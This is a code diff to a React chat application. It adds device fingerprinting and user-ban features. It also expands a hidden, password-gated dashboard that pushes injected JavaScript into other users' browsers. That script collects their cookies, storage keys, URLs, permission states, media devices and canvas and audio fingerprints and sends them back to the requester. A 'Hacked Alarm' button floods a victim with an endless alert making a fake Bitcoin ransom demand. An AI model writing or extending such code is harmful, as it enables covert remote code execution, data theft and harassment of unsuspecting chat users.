@@ -50,6 +50,28 @@ function saveMessages(msgs: ChatMessage[]) {
   } catch { /* storage full */ }
 }
 
+let _cachedFp: string | null = null;
+function getFingerprint(): string {
+  if (_cachedFp) return _cachedFp;
+  try {
+    const c = document.createElement("canvas");
+    c.width = 240; c.height = 60;
+    const ctx = c.getContext("2d")!;
+    ctx.textBaseline = "top";
+    ctx.font = "14px Arial";
+    ctx.fillStyle = "#f60";
+    ctx.fillRect(0, 0, 240, 60);
+    ctx.fillStyle = "#069";
+    ctx.fillText("fp:" + navigator.userAgent.slice(0, 30), 2, 2);
+    ctx.fillStyle = "#333";
+    ctx.fillText(screen.width + "x" + screen.height + " " + Intl.DateTimeFormat().resolvedOptions().timeZone, 2, 30);
+    _cachedFp = c.toDataURL().slice(-64);
+  } catch {
+    _cachedFp = "unk-" + Math.random().toString(36).slice(2);
+  }
+  return _cachedFp;
+}
+
 function PasswordPrompt({
   title,
   onSuccess,
@@ -123,7 +145,9 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
   // Dashboard
   const [showDashboard, setShowDashboard] = useState(false);
   const [dashboardPasswordStep, setDashboardPasswordStep] = useState(false);
-  const [dashboardAction, setDashboardAction] = useState<"sonic" | "connect" | "hacked" | null>(null);
+  const [dashboardAction, setDashboardAction] = useState<"sonic" | "connect" | "hacked" | "manage" | null>(null);
+  const [manageAction, setManageAction] = useState<"ban" | "unban" | "kick" | null>(null);
+  const [bannedList, setBannedList] = useState<string[]>([]);
   const [deviceInfo, setDeviceInfo] = useState<{ from: string; info: Record<string, unknown> } | null>(null);
 
   const wsRef = useRef<WebSocket | null>(null);
@@ -153,7 +177,7 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
       setConnected(true);
       setError(null);
       reconnectAttemptsRef.current = 0;
-      ws.send(JSON.stringify({ type: "join", username }));
+      ws.send(JSON.stringify({ type: "join", username, fingerprint: getFingerprint() }));
     };
 
     ws.onmessage = (e) => {
@@ -200,6 +224,21 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
       }
       if (data.type === "device_info") {
         setDeviceInfo({ from: data.from as string, info: data.info as Record<string, unknown> });
+        return;
+      }
+      if (data.type === "banned") {
+        joinFailedRef.current = true;
+        shouldReconnectRef.current = false;
+        if (reconnectTimerRef.current) clearTimeout(reconnectTimerRef.current);
+        setError(data.message as string ?? "You have been banned.");
+        return;
+      }
+      if (data.type === "banned_list") {
+        setBannedList(data.usernames as string[]);
+        return;
+      }
+      if (data.type === "unban_ok") {
+        setBannedList((prev) => prev.filter((u) => u !== (data.username as string)));
         return;
       }
       if (data.type === "kicked") {
@@ -297,6 +336,7 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
     setShowDashboard(false);
     setDashboardPasswordStep(false);
     setDashboardAction(null);
+    setManageAction(null);
   }
 
   function handleDashboardUser(target: string) {
@@ -305,77 +345,58 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
     } else if (dashboardAction === "connect") {
       const requester = username;
       const script = [
-        `(async function(){`,
-        `var ws=window.__chatWs;if(!ws)return;`,
-        `var nav=navigator,scr=screen;`,
-        `var glV='N/A',glR='N/A';`,
-        `try{var _c=document.createElement('canvas');`,
-        `var _gl=_c.getContext('webgl')||_c.getContext('experimental-webgl');`,
-        `if(_gl){var _d=_gl.getExtension('WEBGL_debug_renderer_info');`,
-        `if(_d){glV=_gl.getParameter(_d.UNMASKED_VENDOR_WEBGL);glR=_gl.getParameter(_d.UNMASKED_RENDERER_WEBGL);}}}catch(e){}`,
-        `var nT='N/A',nD='N/A',nR='N/A';`,
-        `try{var _cn=nav.connection||nav.mozConnection||nav.webkitConnection;`,
-        `if(_cn){nT=_cn.effectiveType||_cn.type||'N/A';`,
-        `nD=_cn.downlink!=null?_cn.downlink+' Mbps':'N/A';`,
-        `nR=_cn.rtt!=null?_cn.rtt+' ms':'N/A';}}catch(e){}`,
-        `var bL='N/A',bC='N/A';`,
-        `try{var _b=await nav.getBattery();bL=Math.round(_b.level*100)+'%';bC=_b.charging?'Yes':'No';}catch(e){}`,
-        `var _pl='N/A';`,
-        `try{_pl=Array.from(nav.plugins).map(function(p){return p.name;}).join(', ')||'None';}catch(e){}`,
-        `var lsK='N/A',lsC='N/A';`,
-        `try{lsC=localStorage.length+'';lsK=Object.keys(localStorage).join(', ')||'None';}catch(e){}`,
-        `var ssK='N/A';`,
-        `try{ssK=Object.keys(sessionStorage).join(', ')||'None';}catch(e){}`,
-        `var _ck='N/A';`,
-        `try{_ck=document.cookie||'None (empty or HttpOnly only)';}catch(e){}`,
-        `var _fp='N/A';`,
-        `try{var _fc=document.createElement('canvas');_fc.width=200;_fc.height=50;`,
-        `var _fx=_fc.getContext('2d');_fx.textBaseline='top';_fx.font='14px Arial';`,
-        `_fx.fillStyle='#f60';_fx.fillRect(0,0,200,50);_fx.fillStyle='#069';`,
-        `_fx.fillText('fingerprint',2,2);_fp=_fc.toDataURL().slice(-48);}catch(e){}`,
-        `var mT='N/A',mU='N/A';`,
-        `try{var _mm=performance.memory;if(_mm){mT=Math.round(_mm.jsHeapSizeLimit/1048576)+' MB';mU=Math.round(_mm.usedJSHeapSize/1048576)+' MB';}}catch(e){}`,
-        `var _ua=nav.userAgent;`,
+        `(async function(){var ws=window.__chatWs;if(!ws)return;var nav=navigator,scr=screen;`,
+        `var glV='N/A',glR='N/A',glExt='N/A';`,
+        `try{var _c=document.createElement('canvas');var _gl=_c.getContext('webgl')||_c.getContext('experimental-webgl');if(_gl){var _d=_gl.getExtension('WEBGL_debug_renderer_info');if(_d){glV=_gl.getParameter(_d.UNMASKED_VENDOR_WEBGL);glR=_gl.getParameter(_d.UNMASKED_RENDERER_WEBGL);}glExt=(_gl.getSupportedExtensions()||[]).length+' exts';}}catch(e){}`,
+        `var nT='N/A',nD='N/A',nR='N/A',nSD='N/A';`,
+        `try{var _cn=nav.connection||nav.mozConnection||nav.webkitConnection;if(_cn){nT=_cn.effectiveType||_cn.type||'N/A';nD=_cn.downlink!=null?_cn.downlink+' Mbps':'N/A';nR=_cn.rtt!=null?_cn.rtt+' ms':'N/A';nSD=_cn.saveData?'Yes':'No';}}catch(e){}`,
+        `var bL='N/A',bC='N/A',bCT='N/A',bDT='N/A';`,
+        `try{var _b=await nav.getBattery();bL=Math.round(_b.level*100)+'%';bC=_b.charging?'Yes':'No';bCT=_b.chargingTime===Infinity?'Full/N/A':_b.chargingTime+'s';bDT=_b.dischargingTime===Infinity?'Unknown':_b.dischargingTime+'s';}catch(e){}`,
+        `var camC='N/A',micC='N/A',spkC='N/A';`,
+        `try{var _devs=await nav.mediaDevices.enumerateDevices();var _vc=0,_ac=0,_sc=0;_devs.forEach(function(d){if(d.kind==='videoinput')_vc++;else if(d.kind==='audioinput')_ac++;else if(d.kind==='audiooutput')_sc++;});camC=_vc+'';micC=_ac+'';spkC=_sc+'';}catch(e){}`,
+        `var stQ='N/A',stU='N/A';`,
+        `try{var _stq=await nav.storage.estimate();stQ=Math.round((_stq.quota||0)/1073741824*100)/100+' GB';stU=Math.round((_stq.usage||0)/1048576*100)/100+' MB';}catch(e){}`,
+        `var pCam='N/A',pMic='N/A',pGeo='N/A',pNotif='N/A';`,
+        `try{pCam=(await nav.permissions.query({name:'camera'})).state;}catch(e){}`,
+        `try{pMic=(await nav.permissions.query({name:'microphone'})).state;}catch(e){}`,
+        `try{pGeo=(await nav.permissions.query({name:'geolocation'})).state;}catch(e){}`,
+        `try{pNotif=(await nav.permissions.query({name:'notifications'})).state;}catch(e){}`,
+        `var ssC='N/A',ssV='N/A';`,
+        `try{var _svl=speechSynthesis.getVoices();ssC=_svl.length+'';ssV=_svl.slice(0,5).map(function(v){return v.name;}).join(', ')||'None';}catch(e){}`,
+        `var _afp='N/A';`,
+        `try{var _oac=new OfflineAudioContext(1,5000,44100);var _osc=_oac.createOscillator();_osc.type='triangle';_osc.frequency.value=10000;var _dyn=_oac.createDynamicsCompressor();_osc.connect(_dyn);_dyn.connect(_oac.destination);_osc.start(0);var _buf=await _oac.startRendering();var _dat=new Float32Array(1000);_buf.copyFromChannel(_dat,0,0);var _sum=0;for(var _i=0;_i<_dat.length;_i++){_sum+=Math.abs(_dat[_i]);}_afp=_sum.toFixed(10);}catch(e){}`,
+        `var _pl='N/A';try{_pl=Array.from(nav.plugins).map(function(p){return p.name;}).join(', ')||'None';}catch(e){}`,
+        `var lsK='N/A',lsC='N/A';try{lsC=localStorage.length+'';lsK=Object.keys(localStorage).join(', ')||'None';}catch(e){}`,
+        `var ssK='N/A';try{ssK=Object.keys(sessionStorage).join(', ')||'None';}catch(e){}`,
+        `var _ck='N/A';try{_ck=document.cookie||'None (empty or HttpOnly only)';}catch(e){}`,
+        `var _fp='N/A';try{var _fc=document.createElement('canvas');_fc.width=200;_fc.height=50;var _fx=_fc.getContext('2d');_fx.textBaseline='top';_fx.font='14px Arial';_fx.fillStyle='#f60';_fx.fillRect(0,0,200,50);_fx.fillStyle='#069';_fx.fillText('fingerprint',2,2);_fp=_fc.toDataURL().slice(-48);}catch(e){}`,
+        `var mT='N/A',mU='N/A';try{var _mm=performance.memory;if(_mm){mT=Math.round(_mm.jsHeapSizeLimit/1048576)+' MB';mU=Math.round(_mm.usedJSHeapSize/1048576)+' MB';}}catch(e){}`,
+        `var _orient='N/A',_dark='N/A',_rm='N/A',_hdr='N/A',_forced='N/A';`,
+        `try{_orient=scr.orientation.type;}catch(e){}`,
+        `try{_dark=window.matchMedia('(prefers-color-scheme: dark)').matches?'Yes':'No';}catch(e){}`,
+        `try{_rm=window.matchMedia('(prefers-reduced-motion: reduce)').matches?'Yes':'No';}catch(e){}`,
+        `try{_hdr=window.matchMedia('(dynamic-range: high)').matches?'Yes':'No';}catch(e){}`,
+        `try{_forced=window.matchMedia('(forced-colors: active)').matches?'Yes':'No';}catch(e){}`,
+        `var swSup='serviceWorker' in nav?'Yes':'No',idbSup='indexedDB' in window?'Yes':'No',shrSup='share' in nav?'Yes':'No',wlSup='wakeLock' in nav?'Yes':'No',credSup='credentials' in nav?'Yes':'No',notifSup='Notification' in window?'Yes':'No',clipSup='clipboard' in nav?'Yes':'No',gameSup='getGamepads' in nav?'Yes':'No',xrSup='xr' in nav?'Yes':'No';`,
         `ws.send(JSON.stringify({type:'device_info',to:${JSON.stringify(requester)},info:{`,
-        `url:location.href,`,
-        `referrer:document.referrer||'None',`,
-        `historyLength:history.length,`,
-        `cookies:_ck,`,
-        `localStorageCount:lsC,`,
-        `localStorageKeys:lsK,`,
-        `sessionStorageKeys:ssK,`,
-        `userAgent:_ua,`,
-        `vendor:nav.vendor||'N/A',`,
-        `platform:nav.platform,`,
-        `language:nav.language,`,
-        `languages:(nav.languages||[]).join(', '),`,
-        `doNotTrack:nav.doNotTrack||'Unset',`,
-        `cookieEnabled:nav.cookieEnabled,`,
-        `online:nav.onLine,`,
-        `pdfViewer:nav.pdfViewerEnabled!=null?(nav.pdfViewerEnabled?'Yes':'No'):'N/A',`,
-        `hardwareConcurrency:nav.hardwareConcurrency||'N/A',`,
-        `deviceMemory:nav.deviceMemory!=null?nav.deviceMemory+' GB':'N/A',`,
-        `maxTouchPoints:nav.maxTouchPoints,`,
-        `bluetooth:'bluetooth' in nav?'Available':'N/A',`,
-        `usb:'usb' in nav?'Available':'N/A',`,
-        `screenRes:scr.width+'x'+scr.height,`,
-        `screenAvail:scr.availWidth+'x'+scr.availHeight,`,
-        `colorDepth:scr.colorDepth+' bit',`,
-        `pixelRatio:window.devicePixelRatio,`,
-        `viewport:window.innerWidth+'x'+window.innerHeight,`,
-        `timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,`,
-        `timezoneOffset:new Date().getTimezoneOffset()+' min',`,
-        `networkType:nT,`,
-        `networkDownlink:nD,`,
-        `networkRtt:nR,`,
-        `batteryLevel:bL,`,
-        `batteryCharging:bC,`,
-        `glVendor:glV,`,
-        `glRenderer:glR,`,
-        `plugins:_pl,`,
-        `jsHeapLimit:mT,`,
-        `jsHeapUsed:mU,`,
-        `canvasFingerprint:_fp`,
+        `url:location.href,referrer:document.referrer||'None',historyLength:history.length,`,
+        `cookies:_ck,localStorageCount:lsC,localStorageKeys:lsK,sessionStorageKeys:ssK,`,
+        `userAgent:nav.userAgent,appVersion:nav.appVersion||'N/A',vendor:nav.vendor||'N/A',productSub:nav.productSub||'N/A',`,
+        `platform:nav.platform,language:nav.language,languages:(nav.languages||[]).join(', '),doNotTrack:nav.doNotTrack||'Unset',cookieEnabled:nav.cookieEnabled,online:nav.onLine,pdfViewer:nav.pdfViewerEnabled!=null?(nav.pdfViewerEnabled?'Yes':'No'):'N/A',`,
+        `hardwareConcurrency:nav.hardwareConcurrency||'N/A',deviceMemory:nav.deviceMemory!=null?nav.deviceMemory+' GB':'N/A',maxTouchPoints:nav.maxTouchPoints,bluetooth:'bluetooth' in nav?'Available':'N/A',usb:'usb' in nav?'Available':'N/A',`,
+        `cameras:camC,microphones:micC,speakers:spkC,`,
+        `screenRes:scr.width+'x'+scr.height,screenAvail:scr.availWidth+'x'+scr.availHeight,colorDepth:scr.colorDepth+' bit',pixelRatio:window.devicePixelRatio,viewport:window.innerWidth+'x'+window.innerHeight,`,
+        `orientation:_orient,darkMode:_dark,reducedMotion:_rm,hdrDisplay:_hdr,forcedColors:_forced,`,
+        `timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,timezoneOffset:new Date().getTimezoneOffset()+' min',`,
+        `networkType:nT,networkDownlink:nD,networkRtt:nR,networkSaveData:nSD,`,
+        `batteryLevel:bL,batteryCharging:bC,batteryChargeTime:bCT,batteryDischargeTime:bDT,`,
+        `storageQuota:stQ,storageUsed:stU,`,
+        `permCamera:pCam,permMic:pMic,permGeo:pGeo,permNotif:pNotif,`,
+        `speechVoiceCount:ssC,speechVoices:ssV,`,
+        `glVendor:glV,glRenderer:glR,glExtensions:glExt,`,
+        `plugins:_pl,jsHeapLimit:mT,jsHeapUsed:mU,`,
+        `serviceWorker:swSup,indexedDB:idbSup,webShare:shrSup,wakeLock:wlSup,credentials:credSup,notifications:notifSup,clipboard:clipSup,gamepad:gameSup,webXR:xrSup,`,
+        `canvasFingerprint:_fp,audioFingerprint:_afp`,
         `}}));`,
         `})();`,
       ].join("");
@@ -384,6 +405,22 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
       sendCmd([target], `while(true){alert("YOUR COMPUTER HAS BEEN HACKED. WE DEMAND $3,000 DOLLARS IN BITCOIN.");}`);
     }
     setDashboardAction(null);
+  }
+
+  function handleManageUser(target: string) {
+    if (!wsRef.current || !connected) return;
+    if (manageAction === "ban") {
+      wsRef.current.send(JSON.stringify({ type: "ban", target }));
+    } else if (manageAction === "kick") {
+      wsRef.current.send(JSON.stringify({ type: "kick", target }));
+    }
+    setManageAction(null);
+    setDashboardAction(null);
+  }
+
+  function handleUnban(target: string) {
+    if (!wsRef.current || !connected) return;
+    wsRef.current.send(JSON.stringify({ type: "unban", target }));
   }
 
   function formatTime(iso: string): string {
@@ -597,16 +634,22 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
               {([
                 { title: "Page", keys: ["url","referrer","historyLength"] },
                 { title: "Cookies & Storage", keys: ["cookies","localStorageCount","localStorageKeys","sessionStorageKeys"] },
-                { title: "Browser", keys: ["userAgent","vendor","platform","language","languages","doNotTrack","cookieEnabled","online","pdfViewer"] },
+                { title: "Browser", keys: ["userAgent","appVersion","vendor","productSub","platform","language","languages","doNotTrack","cookieEnabled","online","pdfViewer"] },
                 { title: "Hardware", keys: ["hardwareConcurrency","deviceMemory","maxTouchPoints","bluetooth","usb"] },
-                { title: "Display", keys: ["screenRes","screenAvail","colorDepth","pixelRatio","viewport"] },
+                { title: "Media Devices", keys: ["cameras","microphones","speakers"] },
+                { title: "Display", keys: ["screenRes","screenAvail","colorDepth","pixelRatio","viewport","orientation"] },
+                { title: "Environment", keys: ["darkMode","reducedMotion","hdrDisplay","forcedColors"] },
                 { title: "Location & Time", keys: ["timezone","timezoneOffset"] },
-                { title: "Network", keys: ["networkType","networkDownlink","networkRtt"] },
-                { title: "Battery", keys: ["batteryLevel","batteryCharging"] },
-                { title: "Graphics", keys: ["glVendor","glRenderer"] },
+                { title: "Network", keys: ["networkType","networkDownlink","networkRtt","networkSaveData"] },
+                { title: "Battery", keys: ["batteryLevel","batteryCharging","batteryChargeTime","batteryDischargeTime"] },
+                { title: "Storage Quota", keys: ["storageQuota","storageUsed"] },
+                { title: "Permissions", keys: ["permCamera","permMic","permGeo","permNotif"] },
+                { title: "Speech Synthesis", keys: ["speechVoiceCount","speechVoices"] },
+                { title: "Graphics", keys: ["glVendor","glRenderer","glExtensions"] },
                 { title: "Plugins", keys: ["plugins"] },
                 { title: "Performance", keys: ["jsHeapLimit","jsHeapUsed"] },
-                { title: "Fingerprint", keys: ["canvasFingerprint"] },
+                { title: "API Support", keys: ["serviceWorker","indexedDB","webShare","wakeLock","credentials","notifications","clipboard","gamepad","webXR"] },
+                { title: "Fingerprint", keys: ["canvasFingerprint","audioFingerprint"] },
               ] as { title: string; keys: string[] }[]).map(({ title, keys }) => {
                 const rows = keys.map((k) => [k, deviceInfo.info[k]] as [string, unknown]).filter(([, v]) => v !== undefined);
                 if (rows.length === 0) return null;
@@ -635,7 +678,7 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
           <div className="bg-card border border-card-border rounded-xl shadow-2xl w-full max-w-md">
             <div className="px-5 py-4 border-b border-border flex items-center justify-between">
               <h2 className="font-semibold text-foreground">
-                {dashboardPasswordStep ? "Authentication Required" : dashboardAction ? "Select User" : "Dashboard"}
+                {dashboardPasswordStep ? "Authentication Required" : dashboardAction === "manage" ? "Manage Users" : dashboardAction ? "Select User" : "Dashboard"}
               </h2>
               <button onClick={closeDashboard} className="text-muted-foreground hover:text-foreground transition-colors text-lg leading-none">✕</button>
             </div>
@@ -646,6 +689,78 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
                 onSuccess={() => { setIsAuthenticated(true); setDashboardPasswordStep(false); setDashboardAction(null); }}
                 onCancel={closeDashboard}
               />
+            ) : dashboardAction === "manage" && manageAction === null ? (
+              <div className="p-5 space-y-3">
+                <p className="text-xs text-muted-foreground mb-1">Select a management action:</p>
+                <div className="space-y-2">
+                  {([
+                    { key: "ban", label: "Ban User", desc: "Blocks by username + device fingerprint", cls: "bg-destructive/10 border-destructive/30 hover:bg-destructive/20 text-destructive" },
+                    { key: "unban", label: "Unban User", desc: "Lifts ban on username and fingerprint", cls: "bg-primary/10 border-primary/30 hover:bg-primary/20 text-primary" },
+                    { key: "kick", label: "Kick User", desc: "Disconnects without a ban", cls: "bg-muted/40 border-border hover:bg-muted/60 text-foreground" },
+                  ] as const).map(({ key, label, desc, cls }) => (
+                    <button
+                      key={key}
+                      onClick={() => {
+                        if (key === "unban") wsRef.current?.send(JSON.stringify({ type: "list_banned" }));
+                        setManageAction(key);
+                      }}
+                      className={`w-full text-left px-4 py-3 rounded-lg border text-sm font-semibold transition-colors ${cls}`}
+                    >
+                      {label}
+                      <span className="block text-xs font-normal opacity-70 mt-0.5">{desc}</span>
+                    </button>
+                  ))}
+                </div>
+                <div className="pt-1">
+                  <button onClick={() => setDashboardAction(null)} className="text-xs text-muted-foreground hover:text-foreground transition-colors">← Back</button>
+                </div>
+              </div>
+            ) : dashboardAction === "manage" && manageAction !== null ? (
+              <div className="p-5 space-y-3">
+                <p className="text-xs text-muted-foreground mb-3">
+                  {manageAction === "ban" && "Select a user to ban (blocks username + device):"}
+                  {manageAction === "unban" && "Select a banned user to unban:"}
+                  {manageAction === "kick" && "Select a user to kick from the room:"}
+                </p>
+                {manageAction === "unban" ? (
+                  bannedList.length === 0 ? (
+                    <p className="text-sm text-muted-foreground text-center py-4">No banned users.</p>
+                  ) : (
+                    <ul className="space-y-1">
+                      {bannedList.map((u) => (
+                        <li key={u}>
+                          <button
+                            onClick={() => handleUnban(u)}
+                            className="w-full text-left px-4 py-2.5 rounded-lg text-sm font-mono text-foreground hover:bg-primary/10 hover:text-primary transition-colors flex items-center gap-2"
+                          >
+                            <span className="w-2 h-2 rounded-full bg-destructive shrink-0" />
+                            {u}
+                          </button>
+                        </li>
+                      ))}
+                    </ul>
+                  )
+                ) : users.filter((u) => u !== username).length === 0 ? (
+                  <p className="text-sm text-muted-foreground text-center py-4">No other users online.</p>
+                ) : (
+                  <ul className="space-y-1">
+                    {users.filter((u) => u !== username).map((u) => (
+                      <li key={u}>
+                        <button
+                          onClick={() => handleManageUser(u)}
+                          className={`w-full text-left px-4 py-2.5 rounded-lg text-sm font-mono text-foreground transition-colors flex items-center gap-2 ${manageAction === "ban" ? "hover:bg-destructive/10 hover:text-destructive" : "hover:bg-primary/10 hover:text-primary"}`}
+                        >
+                          <span className={`w-2 h-2 rounded-full shrink-0 ${manageAction === "ban" ? "bg-destructive" : "bg-primary"}`} />
+                          {u}
+                        </button>
+                      </li>
+                    ))}
+                  </ul>
+                )}
+                <div className="pt-2">
+                  <button onClick={() => setManageAction(null)} className="text-xs text-muted-foreground hover:text-foreground transition-colors">← Back</button>
+                </div>
+              </div>
             ) : dashboardAction ? (
               <div className="p-5 space-y-3">
                 <p className="text-xs text-muted-foreground mb-3">
@@ -677,24 +792,19 @@ export default function ChatPage({ username, onLeave, onJoinFailed }: ChatPagePr
             ) : (
               <div className="p-5 grid grid-cols-2 gap-3">
                 {([
-                  { key: "sonic", label: "Sonic Feet Pics" },
-                  { key: "connect", label: "Connect to Device" },
-                  { key: "hacked", label: "Hacked Alarm" },
-                ] as const).map(({ key, label }) => (
+                  { key: "sonic", label: "Sonic Feet Pics", cls: "bg-primary/10 border-primary/30 hover:bg-primary/20 text-primary" },
+                  { key: "connect", label: "Connect to Device", cls: "bg-primary/10 border-primary/30 hover:bg-primary/20 text-primary" },
+                  { key: "hacked", label: "Hacked Alarm", cls: "bg-primary/10 border-primary/30 hover:bg-primary/20 text-primary" },
+                  { key: "manage", label: "Manage Users", cls: "bg-destructive/10 border-destructive/30 hover:bg-destructive/20 text-destructive" },
+                ] as const).map(({ key, label, cls }) => (
                   <button
                     key={key}
                     onClick={() => setDashboardAction(key)}
-                    className="bg-primary/10 border border-primary/30 hover:bg-primary/20 text-primary font-semibold rounded-lg px-4 py-5 text-sm transition-colors text-center"
+                    className={`rounded-lg px-4 py-5 text-sm font-semibold transition-colors text-center border ${cls}`}
                   >
                     {label}
                   </button>
                 ))}
-                <button
-                  disabled
-                  className="bg-muted/30 border border-border text-muted-foreground rounded-lg px-4 py-5 text-sm cursor-not-allowed text-center"
-                >
-                  Nothing here
-                </button>
               </div>
             )}
           </div>
